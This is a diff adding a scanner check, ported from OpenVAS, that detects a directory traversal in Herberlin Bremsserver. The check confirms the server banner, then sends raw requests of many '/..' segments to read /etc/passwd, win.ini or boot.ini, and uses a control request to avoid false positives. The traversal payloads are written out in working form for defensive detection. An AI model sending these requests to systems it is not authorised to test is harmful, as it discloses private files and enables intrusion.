@@ -1,0 +1,144 @@
+# Herberlin Bremsserver <= 3.0 — directory traversal through plain "/.." segments.
+#
+# The server joins the request path to its document root without removing
+# "/.." segments, so a long run of them climbs out of the root and the server
+# returns any file it can read.
+#
+# Detection (benign, read-only): the Server header must announce Herberlin
+# Bremsserver, then GET 49 "/.." segments followed by etc/passwd, windows/win.ini
+# or boot.ini and match the signature of the file. QoD 75. tcp_connect with a
+# verbatim request line (an HTTP client would normalise the dot segments).
+#
+# Improvements over the source NASL:
+#   - A control request (same URL, the directory replaced by a random absent
+#     one) must come back WITHOUT file content, so a blanket responder or a
+#     honeypot is not reported (fail-closed: no control reply, no finding).
+#   - No file content is put in the finding.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_herberlin_bremsserver_dir_trav_vuln.nasl
+# (GPL-2.0-only).
+uid: 27f88c84-64c1-4878-bd96-781a2eff07b2
+name: "Herberlin Bremsserver directory traversal file disclosure"
+description: |
+  Tests a Herberlin Bremsserver web server for the directory traversal that lets a client
+  read files outside the document root. The feed first checks that the Server
+  header announces Herberlin Bremsserver, then sends raw GET requests whose path is 49
+  "/.." segments followed by etc/passwd, windows/win.ini or
+  boot.ini. The root entry of /etc/passwd, the [fonts] section of win.ini or
+  the [boot loader] section of boot.ini in a 200 reply confirms that files
+  outside the document root can be read. A control request with an absent
+  random directory in place of the file's directory must not return file
+  content, so a server that answers every request with the same content is not
+  reported. Only these world-readable files are read and no file content is
+  included in the evidence.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [herberlin-bremsserver, path-traversal, file-read, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: init-front
+    action: set_var
+    var_name: front
+    var_value: {connected: false, banner: ""}
+
+  - id: init-probe
+    action: set_var
+    var_name: probe
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctrl
+    action: set_var
+    var_name: ctrl
+    var_value: {connected: false, banner: ""}
+
+  - id: init-hit
+    action: set_var
+    var_name: hit
+    var_value: false
+    loop:
+      var: u
+      over:
+        - "/../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../etc/passwd"
+        - "/../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../windows/win.ini"
+        - "/../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../boot.ini"
+
+  - id: init-ctrl-hit
+    action: set_var
+    var_name: ctrl_hit
+    var_value: false
+
+  - id: init-gate
+    action: set_var
+    var_name: is_herberlin
+    var_value: false
+
+  - id: banner
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET / HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: front
+
+  - id: gate
+    action: script
+    code: |
+      type_of(front.banner) == "string" && egrep("(?mi)^Server:[ \\t]*Herberlin Bremsserver", front.banner) != ""
+    store_as: is_herberlin
+
+  - id: read-file
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{u}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    condition: "is_herberlin && hit == false"
+    store_as: probe
+
+  - id: content
+    action: script
+    code: |
+      type_of(probe.banner) == "string" && ereg("^HTTP/1\\.[01] 200", probe.banner) && (egrep("(?mi)^\\[fonts\\]", probe.banner) != "" || egrep("(?mi)^\\[boot loader\\]", probe.banner) != "" || egrep("(?m)^root:[^:\\r\\n]*:0:[01]:", probe.banner) != "")
+    condition: "is_herberlin && hit == false"
+    store_as: hit
+
+  - id: ctrl-path
+    action: script
+    code: |
+      ereg_replace("/boot\\.ini$", "/noctis-" + oob_token + "/boot.ini", ereg_replace("/(etc|windows)/", "/noctis-" + oob_token + "/", u))
+    condition: "hit"
+    store_as: ctrl_path
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{ctrl_path}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    condition: "hit"
+    store_as: ctrl
+
+  - id: control-content
+    action: script
+    code: |
+      type_of(ctrl.banner) != "string" || egrep("(?mi)^\\[fonts\\]", ctrl.banner) != "" || egrep("(?mi)^\\[boot loader\\]", ctrl.banner) != "" || egrep("(?m)^[^:\\r\\n<>]+:[^:\\r\\n]*:0:[0-9]+:", ctrl.banner) != ""
+    condition: "hit"
+    store_as: ctrl_hit
+
+  # source is the request path (u), never the reply: the file content must not become evidence.
+  - id: report
+    action: match
+    source: u
+    pattern: "(passwd|win\\.ini|boot\\.ini)$"
+    condition: "hit && ctrl.connected && ctrl_hit == false"
+    on_match:
+      finding:
+        title: "Herberlin Bremsserver directory traversal file disclosure"
+        description: "The Herberlin Bremsserver web server did not remove dot segments from the path: a request climbing out of the document root returned a system file (the root entry of /etc/passwd, the [fonts] section of win.ini or the [boot loader] section of boot.ini), while the same request for an absent directory returned no file content. Any other file the server account can read can be retrieved the same way."
+        remediation: "Upgrade Herberlin Bremsserver to a release that rejects dot segments, or replace it, and restrict the file access of the server account."
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "{{u}} returned a system file; control for an absent directory returned no file content"
+      stop: true
